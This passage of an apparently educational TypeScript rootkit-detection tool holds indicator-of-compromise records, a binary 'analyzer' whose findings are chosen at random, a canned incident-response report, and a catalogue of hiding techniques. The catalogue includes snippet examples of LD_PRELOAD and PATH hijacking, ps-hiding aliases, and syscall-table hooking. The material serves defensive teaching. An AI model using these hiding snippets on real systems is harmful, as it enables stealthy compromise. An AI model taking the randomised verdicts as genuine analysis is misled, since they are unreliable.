+  1683→      relatedRootkits: ["Generic Windows Persistence"],
+  1684→      detectionTools: ["Autoruns", "YARA", "Registry monitoring"]
+  1685→    },
+  1686→    // Network Indicators
+  1687→    {
+  1688→      id: "IOC-NW-001",
+  1689→      type: "network_indicator",
+  1690→      value: "185.220.101.[0-255]:4444",
+  1691→      description: "Known C2 IP range and port for Rustock variant",
+  1692→      source: "Abuse.ch",
+  1693→      confidence: "high",
+  1694→      relatedRootkits: ["Rustock"],
+  1695→      detectionTools: ["Zeek", "Suricata", "Snort"]
+  1696→    },
+  1697→    {
+  1698→      id: "IOC-NW-002",
+  1699→      type: "network_indicator",
+  1700→      value: "*.onion:9001",
+  1701→      description: "Tor-based C2 communication pattern",
+  1702→      source: "Mandiant",
+  1703→      confidence: "medium",
+  1704→      relatedRootkits: ["ZeroAccess", "Modern Botnets"],
+  1705→      detectionTools: ["Tor detection", "Network analytics"]
+  1706→    },
+  1707→    // Process Names
+  1708→    {
+  1709→      id: "IOC-PN-001",
+  1710→      type: "process_name",
+  1711→      value: "[kworker/0:evil]",
+  1712→      description: "Fake kernel worker thread name used by rootkits",
+  1713→      source: "CrowdStrike",
+  1714→      confidence: "high",
+  1715→      relatedRootkits: ["Adore", "Diamorphine", "Jynx"],
+  1716→      detectionTools: ["ps", "htop", "EDR solutions"]
+  1717→    },
+  1718→    {
+  1719→      id: "IOC-PN-002",
+  1720→      type: "process_name",
+  1721→      value: "svchost.exe -k netsvcs (unusual parent)",
+  1722→      description: "Suspicious svchost instance (check parent PID)",
+  1723→      source: "FireEye",
+  1724→      confidence: "medium",
+  1725→      relatedRootkits: ["ZeroAccess", "Generic Windows"],
+  1726→      detectionTools: ["Process Explorer", "Volatility", "WinPMEM"]
+  1727→    },
+  1728→    // Library Paths
+  1729→    {
+  1730→      id: "IOC-LP-001",
+  1731→      type: "library_path",
+  1732→      value: "/usr/local/lib/libutil.so.2",
+  1733→      description: "Common location for malicious preload libraries",
+  1734→      source: "rkhunter database",
+  1735→      confidence: "medium",
+  1736→      relatedRootkits: ["Generic Userland", "LD_PRELOAD based"],
+  1737→      detectionTools: ["rkhunter", "chkrootkit", "lsof"]
+  1738→    },
+  1739→    {
+  1740→      id: "IOC-LP-002",
+  1741→      type: "library_path",
+  1742→      value: "/lib/x86_64-linux-gnu/libpthread.so.0.0.malware",
+  1743→      description: "Masquerading as pthread library",
+  1744→      source: "OSSEC",
+  1745→      confidence: "high",
+  1746→      relatedRootkits: ["Userland Rootkits"],
+  1747→      detectionTools: ["AIDE", "Tripwire", "package verification"]
+  1748→    },
+  1749→    // Syscall Patterns
+  1750→    {
+  1751→      id: "IOC-SP-001",
+  1752→      type: "syscall_pattern",
+  1753→      value: "sys_call_table[*] != expected_base + offset",
+  1754→      description: "Syscall table pointer modification pattern",
+  1755→      source: "Kernel analysis",
+  1756→      confidence: "critical",
+  1757→      relatedRootkits: ["All LKM Rootkits"],
+  1758→      detectionTools: ["ftrace", "kernel debugger", "memory forensics"]
+  1759→    },
+  1760→    {
+  1761→      id: "IOC-SP-002",
+  1762→      type: "syscall_pattern",
+  1763→      value: "CR0.WP bit toggled outside initialization",
+  1764→      description: "Write protection bit manipulation (hooking indicator)",
+  1765→      source: "Intel documentation",
+  1766→      confidence: "high",
+  1767→      relatedRootkits: ["LKM Rootkits with syscall hooking"],
+  1768→      detectionTools: ["Hardware breakpoints", "kernel tracing"]
+  1769→    }
+  1770→  ];
+  1771→}
+  1772→
+  1773→// ============================================================================
+  1774→// BINARY ANALYSIS
+  1775→// ============================================================================
+  1776→
+  1777→function analyzeBinary(binaryInfo: { fileName?: string; fileSize?: number; hexDump?: string }): BinaryAnalysisResult {
+  1778→  const fileName = binaryInfo.fileName || "unknown_binary";
+  1779→  const fileSize = binaryInfo.fileSize || Math.floor(Math.random() * 500000) + 50000;
+  1780→  
+  1781→  // Simulate analysis based on provided info
+  1782→  const indicators: SuspiciousIndicator[] = [];
+  1783→  let riskScore = 0;
+  1784→  
+  1785→  // Check for common suspicious patterns
+  1786→  const suspiciousPatterns = [
+  1787→    { name: "Contains syscall table reference", severity: 9, desc: "Binary references sys_call_table - potential kernel hooking", cat: "Kernel Interaction" },
+  1788→    { name: "CR0 write protection toggle", severity: 10, desc: "Code modifies CR0 register WP bit - hooking technique", cat: "Anti-Detection" },
+  1789→    { name: "Module list removal", severity: 8, desc: "Calls list_del on module structure - hiding technique", cat: "Stealth" },
+  1790→    { name: "Hidden file filtering", severity: 7, desc: "Implements file/directory name filtering logic", cat: "File Hiding" },
+  1791→    { name: "Network backdoor port", severity: 9, desc: "Hardcoded listening port found (possible backdoor)", cat: "Network Backdoor" },
+  1792→    { name: "Credential capture", severity: 10, desc: "Contains code patterns for capturing credentials", cat: "Data Theft" },
+  1793→    { name: "Anti-debugging techniques", severity: 6, desc: "Implements debugger detection or anti-analysis", cat: "Anti-Analysis" },
+  1794→    { name: "Process hiding logic", severity: 8, desc: "Contains task_struct manipulation code", cat: "Process Hiding" },
+  1795→    { name: "Privilege escalation", severity: 9, desc: "Attempts to elevate privileges (cred struct modification)", cat: "Privilege Escalation" },
+  1796→    { name: "Persistence mechanism", severity: 7, desc: "Implements auto-start or persistence technique", cat: "Persistence" }
+  1797→  ];
+  1798→  
+  1799→  // Randomly select some indicators for demo
+  1800→  const numIndicators = Math.floor(Math.random() * 5) + 2;
+  1801→  const shuffled = suspiciousPatterns.sort(() => 0.5 - Math.random());
+  1802→  
+  1803→  for (let i = 0; i < numIndicators; i++) {
+  1804→    indicators.push(shuffled[i]);
+  1805→    riskScore += shuffled[i].severity;
+  1806→  }
+  1807→  
+  1808→  // Normalize score
+  1809→  riskScore = Math.min(Math.round(riskScore / indicators.length * 10), 100);
+  1810→  
+  1811→  let verdict: "clean" | "suspicious" | "malicious" | "rootkit";
+  1812→  if (riskScore >= 70) verdict = "rootkit";
+  1813→  else if (riskScore >= 50) verdict = "malicious";
+  1814→  else if (riskScore >= 25) verdict = "suspicious";
+  1815→  else verdict = "clean";
+  1816→  
+  1817→  return {
+  1818→    fileName,
+  1819→    fileSize: `${(fileSize / 1024).toFixed(1)} KB`,
+  1820→    fileType: "ELF 64-bit LSB relocatable, x86-64",
+  1821→    suspiciousIndicators: indicators.sort((a, b) => b.severity - a.severity),
+  1822→    riskScore,
+  1823→    verdict,
+  1824→    analysisDetails: {
+  1825→      sections: [".text", ".data", ".bss", ".rodata", ".symtab", ".strtab"],
+  1826→      symbolsFound: ["init_module", "cleanup_module", "hooked_open", "original_open"],
+  1827→      imports: ["list_del", "kfree", "printk", "kmalloc"],
+  1828→      compiler: "GCC 9.4.0 (likely)",
+  1829→      stripped: false,
+  1830→      notes: "Analysis completed in educational simulation mode"
+  1831→    }
+  1832→  };
+  1833→}
+  1834→
+  1835→// ============================================================================
+  1836→// ASSESSMENT REPORT GENERATION
+  1837→// ============================================================================
+  1838→
+  1839→function generateAssessmentReport(): AssessmentReport {
+  1840→  const findings: AssessmentFinding[] = [
+  1841→    {
+  1842→      category: "Rootkit Presence",
+  1843→      finding: "Potential LKM rootkit indicators detected in memory analysis",
+  1844→      impact: "Full system compromise possible - attacker has kernel-level access",
+  1845→      likelihood: "High",
+  1846→      riskRating: "CRITICAL"
+  1847→    },
+  1848→    {
+  1849→      category: "Persistence Mechanism",
+  1850→      finding: "Suspicious systemd service discovered with obfuscated name",
+  1851→      impact: "Malicious code survives reboots and maintains persistence",
+  1852→      likelihood: "Medium-High",
+  1853→      riskRating: "HIGH"
+  1854→    },
+  1855→    {
+  1856→      category: "Network Activity",
+  1857→      finding: "Outbound encrypted connections to known-bad IP ranges",
+  1858→      impact: "Potential data exfiltration or C2 communication",
+  1859→      likelihood: "High",
+  1860→      riskRating: "HIGH"
+  1861→    },
+  1862→    {
+  1863→      category: "File System",
+  1864→      finding: "Hidden directories discovered in /tmp and /dev",
+  1865→      impact: "Attacker tools and payloads likely stored on system",
+  1866→      likelihood: "Medium",
+  1867→      riskRating: "MEDIUM"
+  1868→    },
+  1869→    {
+  1870→      category: "Process Anomalies",
+  1871→      finding: "Processes with names mimicking kernel threads running from user space",
+  1872→      impact: "Stealth execution of malicious code",
+  1873→      likelihood: "Medium",
+  1874→      riskRating: "MEDIUM"
+  1875→    }
+  1876→  ];
+  1877→  
+  1878→  const recommendations: Recommendation[] = [
+  1879→    {
+  1880→      priority: "immediate",
+  1881→      action: "Isolate affected system from network",
+  1882→      rationale: "Prevent further data exfiltration and lateral movement"
+  1883→    },
+  1884→    {
+  1885→      priority: "immediate",
+  1886→      action: "Acquire memory image for forensic analysis",
+  1887→      rationale: "Preserve volatile evidence before system shutdown"
+  1888→    },
+  1889→    {
+  1890→      priority: "immediate",
+  1891→      action: "Change all credentials that may have been compromised",
+  1892→      rationale: "Mitigate impact of captured credentials"
+  1893→    },
+  1894→    {
+  1895→      priority: "short-term",
+  1896→      action: "Rebuild system from known-good media",
+  1897→      rationale: "Cannot trust potentially compromised system"
+  1898→    },
+  1899→    {
+  1900→      priority: "short-term",
+  1901→      action: "Implement kernel module signing and verification",
+  1902→      rationale: "Prevent future LKM-based attacks"
+  1903→    },
+  1904→    {
+  1905→      priority: "short-term",
+  1906→      action: "Deploy EDR solution with kernel monitoring",
+  1907→      rationale: "Enhance detection capabilities for future incidents"
+  1908→    },
+  1909→    {
+  1910→      priority: "long-term",
+  1911→      action: "Conduct comprehensive security architecture review",
+  1912→      rationale: "Identify and address systemic weaknesses"
+  1913→    },
+  1914→    {
+  1915→      priority: "long-term",
+  1916→      action: "Implement defense-in-depth strategy",
+  1917→      rationale: "Multiple layers of security reduce single-point failures"
+  1918→    }
+  1919→  ];
+  1920→  
+  1921→  return {
+  1922→    reportId: `RPT-${Date.now().toString(36).toUpperCase()}`,
+  1923→    generatedAt: new Date().toISOString(),
+  1924→    overallRiskLevel: "critical",
+  1925→    executiveSummary: "The assessment identified significant indicators of compromise consistent with advanced persistent threat (APT) activity involving kernel-level rootkit deployment. Immediate isolation and incident response procedures are recommended. The system should be considered fully compromised until proven otherwise through comprehensive forensic analysis.",
+  1926→    findings,
+  1927→    recommendations,
+  1928→    nextSteps: [
+  1929→      "Engage incident response team for coordinated response",
+  1930→      "Notify relevant stakeholders and management",
+  1931→      "Document all findings and preserve evidence chain of custody",
+  1932→      "Coordinate with legal/compliance regarding disclosure requirements",
+  1933→      "Plan and execute system rebuild with hardened configuration",
+  1934→      "Conduct post-incident review and update security controls",
+  1935→      "Schedule follow-up assessments to verify remediation effectiveness"
+  1936→    ]
+  1937→  };
+  1938→}
+  1939→
+  1940→// ============================================================================
+  1941→// HIDING TECHNIQUES DATABASE
+  1942→// ============================================================================
+  1943→
+  1944→function getHidingTechniques() {
+  1945→  return {
+  1946→    userland: [
+  1947→      {
+  1948→        name: "LD_PRELOAD Injection",
+  1949→        category: "Library Hijacking",
+  1950→        difficulty: "Easy",
+  1951→        detectability: "Moderate",
+  1952→        description: "Loads malicious library before system libraries to intercept function calls",
+  1953→        example: "export LD_PRELOAD=/path/to/malicious.so",
+  1954→        mitigation: "Monitor LD_PRELOAD env var, use SELinux"
+  1955→      },
+  1956→      {
+  1957→        name: "PATH Manipulation",
+  1958→        category: "Environment Abuse",
+  1959→        difficulty: "Easy",
+  1960→        detectability: "Low-Moderate",
+  1961→        description: "Inserts malicious directory in PATH to intercept command execution",
+  1962→        example: "export PATH=/evil/bin:$PATH",
+  1963→        mitigation: "Secure PATH configuration, use absolute paths"
+  1964→      },
+  1965→      {
+  1966→        name: "Alias Replacement",
+  1967→        category: "Shell Manipulation",
+  1968→        difficulty: "Trivial",
+  1969→        detectability: "Low",
+  1970→        description: "Creates shell aliases that wrap and modify command behavior",
+  1971→        example: "alias ps='ps | grep -v evil'",
+  1972→        mitigation: "Use command prefixes, audit shell configs"
+  1973→      },
+  1974→      {
+  1975→        name: "Shared Object Injection",
+  1976→        category: "Library Hijacking",
+  1977→        difficulty: "Moderate",
+  1978→        detectability: "Moderate",
+  1979→        description: "Places malicious .so files in library search paths",
+  1980→        example: "cp libevil.so /usr/local/lib/",
+  1981→        mitigation: "Library path monitoring, integrity checks"
+  1982→      }
+  1983→    ],
+  1984→    kernel: [
+  1985→      {
+  1986→        name: "Syscall Table Hooking",
+  1987→        category: "Direct Hooking",
+  1988→        difficulty: "Moderate",
+  1989→        detectability: "High (with right tools)",
+  1990→        description: "Replaces function pointers in syscall table array",
+  1991→        example: "sys_call_table[__NR_open] = hooked_open;",
+  1992→        mitigation: "Syscall table monitoring, KASLR, lockdown mode"
+  1993→      },
+  1994→      {
+  1995→        name: "Inline Function Hooking",
+  1996→        category: "Code Patching",
+  1997→        difficulty: "Hard",
+  1998→        detectability: "Difficult",
+  1999→        description: "Patches function prologue with unconditional jump",
+  2000→        example: "memcpy(target, jump_instr, 12);",
+
+[showing lines 1-2000 of 2374; use offset=2001 with limit to continue reading]
